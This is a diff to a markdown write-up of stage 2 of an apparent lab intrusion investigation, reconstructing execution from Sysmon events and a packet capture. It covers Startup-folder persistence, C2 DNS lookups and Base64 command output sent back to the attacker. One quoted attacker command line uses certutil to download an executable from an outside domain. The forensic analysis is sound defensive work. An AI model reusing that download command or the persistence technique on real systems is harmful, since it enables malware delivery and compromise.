@@ -1,129 +1,63 @@
-# Stage 2 Execution – Malicious Command Analysis
+# Stage 2 - Execution
 
-## 1. Investigation Overview
+Execution of the payload followed the document macro within the same minute, and this stage is where the archive and the second-stage binaries reach the disk.
 
-Following the initial investigation of the malicious Word document, additional findings revealed that the document successfully executed a Base64-encoded command.
+## What the telemetry shows
 
-This discovery indicates that the initial document execution triggered an additional execution stage, requiring further investigation to uncover the actual commands and subsequent system activity.
+**1. An archive is written into the user's Startup folder (Sysmon Event ID 11).**
 
-## 2. Key Findings
+Sysmon attributes the file creation to `C:\Windows\SysWOW64\sdiagnhost.exe`, process id 2628, running as `TEMPEST\benimaru`:
 
-The initial findings established the following:
+- TargetFilename: `C:\Users\benimaru\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\update.zip`
+- CreationUtcTime: `2022-06-20 17:13:37.822`
+- RuleName: `T1023`
 
-- The malicious document successfully executed a Base64-encoded command.
-- Decoding the Base64 string reveals the command chain executed by the document.
-- The identified Autostart execution reflects `explorer.exe` as its parent process.
-- Child processes associated with `explorer.exe` during the relevant timeframe may provide evidence of subsequent execution activity.
+Writing into `Startup` is the persistence decision, not an incidental download. Anything placed in that folder runs at logon for that user. The writing process being a Windows diagnostic binary in `SysWOW64` is what makes the event worth pulling out of the 2,559 Sysmon records.
 
-## 3. Base64 Command Analysis
+Evidence: [childprocess1.png.png](../../Evidence/03-Stage-2-Execution/childprocess1.png.png)
 
-Base64 encoding can be used to represent commands in an encoded format rather than displaying their contents directly.
+**2. `certutil` is used as the downloader (Sysmon Event ID 1).**
 
-In this incident, the malicious document successfully executed an encoded Base64 command.
+The command line recorded for the child process:
 
-The decoded content is essential for understanding the attacker's execution strategy and identifying the commands triggered by the document.
+```
+"C:\Windows\system32\certutil.exe" -urlcache -split -f http://phishteam.xyz/02dcf07/first.exe C:\Users\Public\Downloads\first.exe
+```
 
-**Investigation Objective:**
+`certutil -urlcache -split -f` fetches a remote file with a binary that is already on every Windows host, so the download needs no added tooling. The destination is `C:\Users\Public\Downloads`, a directory every local user can write to. The same view shows `whoami.exe` in the following rows, so the operator's enumeration starts immediately after the download.
 
-- Identify the encoded command.
-- Decode the Base64 content.
-- Examine the resulting command chain.
-- Identify the processes and execution mechanisms involved.
+Evidence: [childprocess2.png.png](../../Evidence/03-Stage-2-Execution/childprocess2.png.png)
 
-The exact encoded string and decoded command will be documented once their corresponding forensic evidence is available.
+**3. The downloaded binary resolves the C2 domain (Sysmon Event ID 22).**
 
-## 4. Process Investigation
+Filtered on the image `C:\Users\Public\Downloads\first.exe`, process id 8948, Sysmon records a DNS query with:
 
-The investigation identified `explorer.exe` as the parent process associated with the Autostart execution.
+- QueryName: `resolvecyber.xyz`
+- QueryStatus: `0`
+- QueryResults: `64:ff9b::a747:dea2;;ffff:167.71.222.162;`
 
-This finding provides an important starting point for investigating subsequent process activity.
+The `ffff:` form is the IPv4 answer carried in an IPv4-mapped IPv6 address, so the host resolved the domain to `167.71.222.162` and reached it over IPv4. The filter matches 27 rows, which is the query repeating rather than one lookup.
 
-The following investigation steps are required:
+Evidence: [resolver.domain4.png](../../Evidence/03-Stage-2-Execution/resolver.domain4.png)
 
-1. Identify the relevant execution timeframe.
-2. Filter Sysmon Process Creation events.
-3. Search for processes associated with `explorer.exe`.
-4. Examine their command-line arguments.
-5. Correlate process identifiers and parent process identifiers.
-6. Identify suspicious child processes and their execution relationships.
+**4. The capture shows the host talking to that address (Brim).**
 
-## 5. Relevant Sysmon Events
+Query `http resolvecyber.xyz | sort ts` over `capture.pcapng` (152.1 KB, 19 minutes of traffic, window Jun 20 2022 17:11:26 to 17:30:51) returns requests from `192.168.254.107` to `167.71.222.162:80` starting at `17:15:14.306`, with the URI `/9ab62b5` and then `/9ab62b5?q=...`.
 
-Two Sysmon event types are particularly important during this stage.
+Evidence: [resolver.malicious.domain3.png.png](../../Evidence/03-Stage-2-Execution/resolver.malicious.domain3.png.png)
 
-| Event ID | Event Type | Investigation Purpose |
-|---|---|---|
-| 1 | Process Creation | Identify processes executed after the malicious document activity. |
-| 11 | File Creation | Identify files created during subsequent execution stages. |
+**5. The `q` parameter is Base64, and it carries command output.**
 
-### Event ID 1 – Process Creation
+Decoded with CyberChef's From Base64 operation, the first captured value reads `whoami - tempest\benimaru`. The query string is not a random identifier; it is the result of a command being sent back to the server. The full command sequence is in [05 - Internal Reconnaissance](../05-Internal-Reconnaissance/analysis.md).
 
-This event provides information about process execution, including:
+Evidence: [command.1.png.png](../../Evidence/05-Internal-Reconnaissance/command.1.png.png)
 
-- Image: Executable file path.
-- CommandLine: Command-line arguments.
-- ProcessId: Identifier of the created process.
-- ParentProcessId: Identifier of the parent process.
-- ParentImage: Parent executable path.
+## Ordering
 
-These fields help reconstruct the process execution chain.
+The order above rests on the packet capture and the Brim timestamps, which are legible to the millisecond. The `UtcTime` values inside the Timeline Explorer payload column are not reliably legible at this resolution, so they are not used to sequence events here. The host does record two Sysmon events of type 2 (file creation time changed), so file timestamps on this machine are not all original either.
 
-### Event ID 11 – File Creation
+## What this does not show
 
-This event helps identify files created during the execution stage.
-
-The investigation should correlate file creation timestamps and file paths with suspicious process activity.
-
-## 6. Investigation Significance
-
-The findings suggest that the malicious document execution involved an additional command execution stage.
-
-Investigating the decoded command, process relationships, and newly created files can help reveal the attacker's next actions.
-
-The relationship between `explorer.exe` and its child processes is particularly important for understanding the observed Autostart execution.
-
-## 7. Investigation Status
-
-**Confirmed Findings:**
-- Successful execution of a Base64-encoded command.
-- `explorer.exe` identified as the parent process associated with the Autostart execution.
-
-**Pending Analysis:**
-- Decoded command chain.
-- Specific child processes.
-- Suspicious command-line arguments.
-- Files created during this stage.
-- Correlation with subsequent network activity.
-
-**Status:** Stage 2 Execution Identified – Detailed Process Analysis Pending.
-## Evidence and Visual Analysis
-
-The following screenshots document process execution activity and DNS-related observations during the Stage 2 execution phase.
-
-### 1. Child Process Investigation – First Observation
-
-![Child Process Investigation 1](../../Evidence/03-Stage-2-Execution/childprocess1.png.png)
-
-### 2. Child Process Investigation – Additional Observation
-
-![Child Process Investigation 2](../../Evidence/03-Stage-2-Execution/childprocess2.png.png)
-
-These screenshots support the investigation of child processes associated with the execution chain.
-
-### 3. DNS Resolver Domain
-
-![Resolver Domain](../../Evidence/03-Stage-2-Execution/resolver.domain4.png)
-
-This evidence is relevant to investigating DNS activity observed during the execution stage.
-
-### 4. Malicious Domain Resolution
-
-![Malicious Domain Resolution](../../Evidence/03-Stage-2-Execution/resolver.malicious.domain3.png.png)
-
-This screenshot documents a DNS-related observation associated with the suspected malicious domain.
-
-## Evidence Correlation
-
-Process execution and DNS observations should be correlated using timestamps and available process information to reconstruct the Stage 2 execution chain.
-
-The exact decoded command and confirmed domain indicators should be documented separately using the
+- No hash or signature for `first.exe`. The repository holds no sample, so the binary cannot be characterised beyond the fact that it resolved the C2 domain.
+- The contents of `update.zip` are not recorded. The telemetry shows the archive being written, not what was inside it.
+- Nothing here shows how the archive's contents executed at logon. That step is inferred from the file's location, not observed in this evidence.
